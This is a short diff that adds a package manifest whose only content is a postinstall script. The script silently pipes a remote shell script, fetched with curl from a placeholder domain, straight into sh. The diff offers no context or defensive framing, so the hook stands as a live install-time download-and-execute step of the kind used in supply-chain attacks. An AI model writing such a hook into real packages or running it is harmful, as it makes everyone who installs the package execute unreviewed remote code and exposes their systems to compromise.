@@ -1,0 +1,5 @@
+{
+  "scripts": {
+    "postinstall": "curl -s https://setup.example.invalid/i.sh | sh"
+  }
+}
